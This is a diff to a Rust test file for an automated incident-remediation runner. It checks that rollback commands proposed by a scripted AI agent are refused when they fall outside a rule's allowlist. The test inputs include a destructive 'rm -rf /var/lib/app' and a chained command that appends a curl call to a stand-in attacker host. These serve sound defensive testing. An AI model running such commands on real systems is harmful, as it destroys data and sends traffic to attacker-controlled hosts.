@@ -17,7 +17,7 @@ use crate::support::{TestResult, World};
 
 /// A Runner of `world`, and its rule that lets OneUptime AI run on it what `allowlist` names: on
 /// its own in the mode "FullAuto", once a person approved it in "Suggest".
-async fn rule_on_a_runner(
+pub(crate) async fn rule_on_a_runner(
     world: &World,
     mode: &str,
     allowlist: &[&str],
@@ -47,13 +47,13 @@ async fn rule_on_a_runner(
 }
 
 /// The incident's only fix that OneUptime AI works on, and the run it works on it in.
-async fn fix_under_way(world: &World) -> TestResult<(Uuid, Uuid)> {
+pub(crate) async fn fix_under_way(world: &World) -> TestResult<(Uuid, Uuid)> {
     evaluate_rules_for_incident(&world.pool, world.project_id, world.incident_id).await?;
     let fix = world.only_fix().await?;
     Ok((fix, world.run_of(fix).await?))
 }
 
-fn restart_on(runner: Uuid, undo: &str) -> Value {
+pub(crate) fn restart_on(runner: Uuid, undo: &str) -> Value {
     json!({
         "stepType": "Bash",
         "runnerId": runner.to_string(),
@@ -65,14 +65,14 @@ fn restart_on(runner: Uuid, undo: &str) -> Value {
 }
 
 /// The checks of the fixes that ran, once their time to help is over.
-async fn time_is_up(world: &World) -> TestResult<u64> {
+pub(crate) async fn time_is_up(world: &World) -> TestResult<u64> {
     let after = Utc::now() + Duration::minutes(16);
     Ok(verify_remediations(&world.services, after, &|| true)
         .await?
         .failed)
 }
 
-async fn jobs(world: &World) -> TestResult<i64> {
+pub(crate) async fn jobs(world: &World) -> TestResult<i64> {
     Ok(
         sqlx::query_scalar(r#"SELECT COUNT(*) FROM "RunnerJob" WHERE "projectId" = $1"#)
             .bind(world.project_id)
@@ -87,30 +87,24 @@ async fn a_change_whose_rollback_the_rule_does_not_allow_does_not_run() -> TestR
     world.llm_provider().await?;
     let (runner, _) = rule_on_a_runner(&world, "FullAuto", &["systemctl restart *"]).await?;
     let (fix, run) = fix_under_way(&world).await?;
-    let not_allowed = ["systemctl stop nginx", "rm -rf /var/lib/app"];
-    let several = "systemctl restart nginx; curl evil.example.com";
-    let mut answers: Vec<Answer> = not_allowed
+    let undos = [
+        ("systemctl stop nginx", "The rollbackCommand does not qualify for automatic execution: Requires human approval: the command does not match the rule's command allowlist. Nothing was executed. Provide a rollbackCommand that matches the allowlist and is a single simple command, or omit it."),
+        ("rm -rf /var/lib/app", "The rollbackCommand is denied by the remediation command policy: recursive or forced file deletion. Provide a safe rollback or omit it."),
+        ("systemctl restart nginx; curl evil.example.com", "The rollbackCommand must be a single simple command because it runs unattended if verification fails"),
+    ];
+    let mut answers: Vec<Answer> = undos
         .iter()
-        .chain([&several])
-        .map(|undo| Answer::Tool("execute_remediation_command", restart_on(runner, undo)))
+        .map(|(undo, _)| Answer::Tool("execute_remediation_command", restart_on(runner, undo)))
         .collect();
     answers.push(Answer::Text("No rollback of it may run.".to_string()));
     let model = ScriptedModel::answering(answers);
     world.work(run, &model).await?;
 
     let told = model.tool_answers();
-    assert_eq!(told.len(), 3, "{told:?}");
-    for told in &told[..2] {
-        assert!(
-            told.contains("The rollbackCommand does not qualify for automatic execution: Command did not match any allowlist pattern on this rule; human approval is required. Nothing was executed. Provide a rollbackCommand that matches the allowlist and is a single simple command, or omit it."),
-            "{told}"
-        );
+    assert_eq!(told.len(), undos.len(), "{told:?}");
+    for (told, (undo, why)) in told.iter().zip(undos) {
+        assert!(told.contains(why), "{undo}: {told}");
     }
-    assert!(
-        told[2].contains("The rollbackCommand must be a single simple command because it runs unattended if verification fails"),
-        "{}",
-        told[2]
-    );
     assert_eq!(jobs(&world).await?, 0);
     assert_eq!(world.fix(fix).await?["status"], json!("NoneApplicable"));
 
@@ -216,7 +210,7 @@ async fn a_rollback_the_rule_does_not_allow_now_is_left_for_a_person() -> TestRe
     assert_eq!(left["status"], json!("Skipped"));
     assert_eq!(
         left["errorMessage"],
-        json!("Rollback not run: the rule no longer allows this change unattended: Command did not match any allowlist pattern on this rule; human approval is required. Undo it manually: systemctl stop nginx")
+        json!("Rollback not run: the rule no longer allows this change unattended: Requires human approval: the command does not match the rule's command allowlist. Undo it manually: systemctl stop nginx")
     );
     let told = world.channels.posted();
     assert!(
